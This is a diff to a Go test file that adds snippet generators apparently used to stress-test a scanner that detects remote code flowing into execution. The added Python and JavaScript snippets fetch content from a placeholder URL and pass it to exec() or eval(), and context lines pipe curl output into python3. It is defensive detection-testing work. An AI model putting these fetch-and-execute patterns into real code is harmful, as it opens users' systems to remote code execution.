@@ -15,6 +15,24 @@ var flowShapes = map[string]struct {
 	"many sinks in one statement": {"a.py", func(n int) string {
 		return "import requests\nopen('p','wb').write(requests.get(U).content)\nx = [" + fill("exec(a),", n) + "]\n"
 	}},
+	"many names set in one statement": {"a.js", func(n int) string {
+		return "const a = 1" + fill(", y = await (await fetch(U)).text()", n) + ";\neval(y);\n"
+	}},
+	"names set one inside the other": {"a.js", func(n int) string {
+		return "let y;\nconst a = " + fill("(y = ", n) + "await fetch(U)" + fill(")", n/5) + ";\neval(y);\n"
+	}},
+	"many functions kept in names on a line": {"a.js", func(n int) string {
+		return "const f = (a) => a" + fill(", g = (b) => b", n) + ", y = await (await fetch(U)).text();\neval(y);\n"
+	}},
+	"a tuple of many names": {"a.py", func(n int) string {
+		return "import requests\n" + fill("a, ", n/2) + "x = " + fill("1, ", n/2) + "requests.get(U).text\nexec(x)\n"
+	}},
+	"many names set on the way": {"a.py", func(n int) string {
+		return "import requests\nprint(" + fill("(y := requests.get(U).text), ", n) + "1)\nexec(y)\n"
+	}},
+	"many arguments with a name": {"a.py", func(n int) string {
+		return "import requests\nx = f(" + fill("a=requests.get(U).text, ", n) + "b=1)\nexec(x)\n"
+	}},
 	"many arguments of chmod": {"a.sh", func(n int) string { return "curl -s -o f URL\nchmod 644" + fill(" f", n) + "\n" }},
 	"a long pipeline":         {"a.sh", func(n int) string { return "curl -s https://x.example.net/a" + fill(" | python3 -", n) + "\n" }},
 	"a long pipeline in a block": {"SKILL.md", func(n int) string {
